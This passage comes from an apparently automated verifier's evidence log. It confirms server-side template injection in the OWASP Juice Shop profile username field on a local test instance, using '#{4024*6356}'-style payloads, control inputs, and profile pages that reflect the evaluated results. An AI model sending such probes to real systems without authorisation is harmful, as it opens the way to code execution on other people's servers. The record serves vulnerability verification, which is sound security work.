+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦\vrf5ee9a5dd10379⟧</p>'
+      facts:
+      - 'Verifier''s observation: its result returned'
+      - '⟦\vrf5ee9a5dd10379⟧: different evaluated result for sum expression'
+    - step: 48
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 40
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd%23%7B4024%2A6356%7D'
+      elapsed_ms: 13
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: 'Second independent pair: username set to vrf5ee9a5dd#{4024*6356}'
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        username=vrf5ee9a5dd#{4024*6356}'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8'
+      facts: []
+    - step: 49
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 21
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140c-05pTUjWuqDOiKqwTdVPMRTN2V68"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        div></nav></header><main style="padding: 16px;"><article id="card" style="min-width:
+        300px; max-width: 900px; margin: 24px auto; padding: 24px; border-radius:
+        12px;"><h5 style="color: #FFFFFF; margin-bottom: 16px;">User Profile</h5><div
+        class="grid"><div class="s12 m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">\vrf5ee9a5dd25576544</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"><label for="url">Image URL:</label><input id="u
+
+        [… characters 2085 to 3584 shown of a 5132-byte answer; full response in evidence/T-035-poc.har]'
+      role: outcome
+      role_label: Profile page reflects evaluated product 25576544
+      request_excerpt: GET /profile HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        \vrf5ee9a5dd25576544</p>'
+      facts:
+      - 'Verifier''s observation: its result returned'
+    - step: 50
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 40
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd%23%7B4024%2B6356%7D'
+      elapsed_ms: 13
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: 'Second pair false control: username set to vrf5ee9a5dd#{4024+6356}'
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        username=vrf5ee9a5dd#{4024+6356}'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8'
+      facts: []
+    - step: 51
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 20
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"1409-0xQAAc6nDJ+dLBjRDXKWoO0RxnE"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        div></nav></header><main style="padding: 16px;"><article id="card" style="min-width:
+        300px; max-width: 900px; margin: 24px auto; padding: 24px; border-radius:
+        12px;"><h5 style="color: #FFFFFF; margin-bottom: 16px;">User Profile</h5><div
+        class="grid"><div class="s12 m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">\vrf5ee9a5dd10380</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"><label for="url">Image URL:</label><input id="url"
+
+        [… characters 2085 to 3584 shown of a 5129-byte answer; full response in evidence/T-035-poc.har]'
+      role: control
+      role_label: Profile page reflects evaluated sum 10380
+      request_excerpt: GET /profile HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        \vrf5ee9a5dd10380</p>'
+      facts:
+      - 'Verifier''s observation: its result returned'
+    - step: 52
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 29
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd_baseline'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:02 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: normal
+      role_label: baseline input
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=vrf5ee9a5dd_baseline⟧'
+      response_excerpt: '⟦HTTP/1.1 302 Found⟧
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        ⟦Found. Redirecting to /profile⟧'
+      facts: []
+      composed_by: verifier
+    - step: 53
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 28
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140a-CjU4HC7KTsI2ksrVtXhCyr1An/Q"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:02 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5130-byte answer; full response in evidence/T-035-poc.har]'
+      role: normal
+      role_label: baseline input, read with /profile
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
+
+        […] excerpt; full record in HAR'
+      facts: []
+      composed_by: verifier
+    - step: 54
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 40
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd%23%7B4024%2A6355%7D'
+      elapsed_ms: 15
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:02 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: true condition
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=vrf5ee9a5dd%23%7B4024%2A6355%7D⟧'
+      response_excerpt: '⟦HTTP/1.1 302 Found⟧
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        ⟦Found. Redirecting to /profile⟧'
+      facts:
+      - 'input, decoded: vrf5ee9a5dd#{4024*6355}'
+      - 'input, decoded: username=vrf5ee9a5dd#{4024*6355}'
+      - 'Compared with the normal request in step 42: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 55
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 19
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140c-hXu0ZNM40AD5ACsYj7ErFy8gmiA"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:02 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        header><main style="padding: 16px;"><article id="card" style="min-width: 300px;
+        max-width: 900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5
+        style="color: #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div
+        class="s12 m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">\vrf5ee9a5dd25572520</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"><label for="url">Image URL:</label><input id="url" type="te
+
+        [… characters 2097 to 3596 shown of a 5132-byte answer; full response in evidence/T-035-poc.har]'
+      role: attack
+      role_label: true condition, read with /profile
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: "HTTP/1.1 200 OK\ncontent-type: text/html; charset=utf-8\n\
+        \n[…]: 5%; margin-left: 5%;\"><p style=\"margin-top: 8px; color: #FFFFFF;\
+        \ text-align: center;\">\\vrf5ee9a5dd⟦25572520⟧</p><form action=\"./profile/image/file\"\
+        \ style=\"margin-top: 16px; width: 90%; margin-right: auto; margin-left: auto;\"\
+        \ method=\"post\" enctype=\"multipart/form-data\"><div class=\"profile-field\"\
+        ><label for=\"picture\">File Upload:</label><input id=\"picture\" type=\"\
+        file\" accept=\"image/*\" name=\"file\" size=\"150\" aria-label=\"Input for\
+        \ selecting the profile picture\"></div><button class=\"fill\" type=\"submit\"\
+        \ style=\"margin-top: 8px; text-transform: capitalize;\" aria-label=\"Button\
+        \ to upload the profile picture\">Upload Picture</button></form><div class=\"\
+        breakLine\" style=\"margin-top: 12px; margin-bottom: 12px; width: 90%; margin-right:\
+        \ auto; margin-left: auto;\"><div class=\"line\"><div></div></div><div class=\"\
+        textOnLine\" style=\"color: #FFFFFF;\">or</div><div class=\"line\"><div></div></div></div><form\
+        \ action=\"./profile/image/url\" style=\"margin-top: 8px; width: 90%; margin-right:\
+        \ auto; margin-left: auto;\" \n[…] excerpt; full record in HAR"
+      facts:
+      - 'its computed result in the answer: yes'
+      - 'Compared with the normal request in step 43: same status 200; the answer
+        differs (5130 → 5132 characters).'
+      composed_by: verifier
+    - step: 56
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 40
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd%23%7B4024%2B6355%7D'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:02 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: false condition
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=vrf5ee9a5dd%23%7B4024%2B6355%7D⟧'
+      response_excerpt: '⟦HTTP/1.1 302 Found⟧
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        ⟦Found. Redirecting to /profile⟧'
+      facts:
+      - 'input, decoded: vrf5ee9a5dd#{4024+6355}'
+      - 'input, decoded: username=vrf5ee9a5dd#{4024+6355}'
+      - 'Compared with the normal request in step 42: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 57
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 20
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"1409-XC71f6YIkOXKIXe4ZmpF5Nf8o2M"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:03 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        header><main style="padding: 16px;"><article id="card" style="min-width: 300px;
+        max-width: 900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5
+        style="color: #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div
+        class="s12 m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">\vrf5ee9a5dd10379</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"><label for="url">Image URL:</label><input id="url" type="text"
+
+        [… characters 2097 to 3596 shown of a 5129-byte answer; full response in evidence/T-035-poc.har]'
+      role: attack
+      role_label: false condition, read with /profile
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        […]: 5%; margin-left: 5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align:
+        center;">\vrf5ee9a5dd⟦10379⟧</p><form action="./profile/image/file" style="margin-top:
+        16px; width: 90%; margin-right: auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" met
+
+        […] excerpt; full record in HAR'
+      facts:
+      - 'its computed result in the answer: yes'
+      - 'Compared with the normal request in step 43: same status 200; the answer
+        differs (5130 → 5129 characters).'
+      composed_by: verifier
+    - step: 58
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 40
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd%23%7B4024%2A6356%7D'
+      elapsed_ms: 13
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:03 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: true condition, second form
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=vrf5ee9a5dd%23%7B4024%2A6356%7D⟧'
+      response_excerpt: '⟦HTTP/1.1 302 Found⟧
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        ⟦Found. Redirecting to /profile⟧'
+      facts:
+      - 'input, decoded: vrf5ee9a5dd#{4024*6356}'
+      - 'input, decoded: username=vrf5ee9a5dd#{4024*6356}'
+      - 'Compared with the normal request in step 42: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 59
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 22
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140c-05pTUjWuqDOiKqwTdVPMRTN2V68"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:03 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        header><main style="padding: 16px;"><article id="card" style="min-width: 300px;
+        max-width: 900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5
+        style="color: #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div
+        class="s12 m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">\vrf5ee9a5dd25576544</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"><label for="url">Image URL:</label><input id="url" type="te
+
+        [… characters 2097 to 3596 shown of a 5132-byte answer; full response in evidence/T-035-poc.har]'
+      role: attack
+      role_label: true condition, second form, read with /profile
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: "HTTP/1.1 200 OK\ncontent-type: text/html; charset=utf-8\n\
+        \n[…]: 5%; margin-left: 5%;\"><p style=\"margin-top: 8px; color: #FFFFFF;\
+        \ text-align: center;\">\\vrf5ee9a5dd⟦25576544⟧</p><form action=\"./profile/image/file\"\
+        \ style=\"margin-top: 16px; width: 90%; margin-right: auto; margin-left: auto;\"\
+        \ method=\"post\" enctype=\"multipart/form-data\"><div class=\"profile-field\"\
+        ><label for=\"picture\">File Upload:</label><input id=\"picture\" type=\"\
+        file\" accept=\"image/*\" name=\"file\" size=\"150\" aria-label=\"Input for\
+        \ selecting the profile picture\"></div><button class=\"fill\" type=\"submit\"\
+        \ style=\"margin-top: 8px; text-transform: capitalize;\" aria-label=\"Button\
+        \ to upload the profile picture\">Upload Picture</button></form><div class=\"\
+        breakLine\" style=\"margin-top: 12px; margin-bottom: 12px; width: 90%; margin-right:\
